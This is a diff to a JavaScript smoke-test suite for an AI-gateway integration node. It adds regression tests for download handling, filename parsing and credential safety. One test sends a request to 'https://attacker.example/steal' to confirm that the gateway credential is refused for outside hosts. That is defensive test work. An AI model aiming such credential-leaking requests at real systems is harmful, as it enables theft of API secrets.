@@ -116,7 +116,7 @@ export async function inferenceSmoke(mock) {
 			{ resource: 'image', operation: 'generate', model: M('openai/gpt-image-1'), prompt: 'cat', outputBinaryPropertyName: 'img', options: { n: 2 } },
 			{ body: { data: [{ b64_json: b64, revised_prompt: 'a cat' }, { b64_json: b64 }] } },
 		);
-		check('POST /v1/images/generations, b64 by default', result.request.path === '/v1/images/generations' && result.request.body.response_format === 'b64_json');
+		check('POST /v1/images/generations, no response_format unless chosen', result.request.path === '/v1/images/generations' && result.request.body.response_format === undefined);
 		check('images become binary properties', result.items[0]?.binary?.img && result.items[0]?.binary?.img_1);
 		check('b64 stripped from JSON', result.items[0]?.json.data[0].b64_json === undefined && result.items[0]?.json.data[0].revised_prompt === 'a cat');
 		result = await scenario(
@@ -251,6 +251,23 @@ export async function inferenceSmoke(mock) {
 
 		result = await scenario('custom', { resource: 'custom', operation: 'request', method: 'POST', path: 'anthropic/v1/messages', query: '{"beta":"true"}', headers: '{"anthropic-version":"2023-06-01"}', body: '{"model":"claude"}', responseFormat: 'json' });
 		check('custom call', result.request.path === '/anthropic/v1/messages' && result.request.query.beta === 'true' && result.request.headers['anthropic-version'] === '2023-06-01' && result.request.body.model === 'claude');
+	}
+
+	console.log('Bifrost: review regressions');
+	{
+		mock.reset();
+		const external = await exec({ resource: 'custom', operation: 'request', method: 'GET', path: 'https://attacker.example/steal', query: '{}', headers: '{}', responseFormat: 'json' });
+		check('absolute URL to another host refused', external.error?.message?.includes('Refusing to send the Bifrost credential') && mock.requests.length === 0, external.error?.message);
+		const sameHost = await scenario('same-host absolute URL', { resource: 'custom', operation: 'request', method: 'GET', path: `${mock.url}/v1/models`, query: '{}', headers: '{}', responseFormat: 'json' });
+		check('absolute URL on the gateway allowed', sameHost.request?.path === '/v1/models');
+		const jsonl = await scenario('jsonl download', { resource: 'file', operation: 'download', provider: 'openai', fileId: 'file_9', outputBinaryPropertyName: 'data' }, { body: Buffer.from('{"a":1}\n{"a":2}\n'), contentType: 'application/jsonl' });
+		check('JSONL download stays binary, extension added', jsonl.items[0]?.binary?.data?.fileName === 'file_9.jsonl' && jsonl.items[0]?.binary?.data?.mimeType === 'application/jsonl', jsonl.items[0]?.binary?.data);
+		const json = await scenario('json container file', { resource: 'container', operation: 'downloadFile', provider: 'openai', containerId: 'c1', fileId: 'f1', outputBinaryPropertyName: 'data' }, { body: Buffer.from('{"audio":"x"}'), contentType: 'application/json' });
+		check('JSON file download is not treated as speech', json.items[0]?.binary?.data !== undefined);
+		const odd = await scenario('odd disposition', { resource: 'file', operation: 'download', provider: 'openai', fileId: 'f', outputBinaryPropertyName: 'data' }, { body: Buffer.from('x'), contentType: 'text/csv', headers: { 'content-disposition': 'attachment; filename="100%.csv"' } });
+		check('raw percent in Content-Disposition does not crash', odd.items[0]?.binary?.data?.fileName === '100%.csv', odd.error?.message);
+		const noName = await scenario('upload without file name', { resource: 'audio', operation: 'transcribe', model: M('openai/whisper-1'), binaryPropertyName: 'data', transcribeOptions: {} }, { body: { text: 'ok' } }, [{ json: {}, binary: { data: { data: Buffer.from('ID3').toString('base64'), mimeType: 'audio/mpeg' } } }]);
+		check('multipart file name gets an extension from the MIME type', noName.request?.raw.toString('latin1').includes('filename="file.mp3"'));
 	}
 
 	console.log('Bifrost: errors');
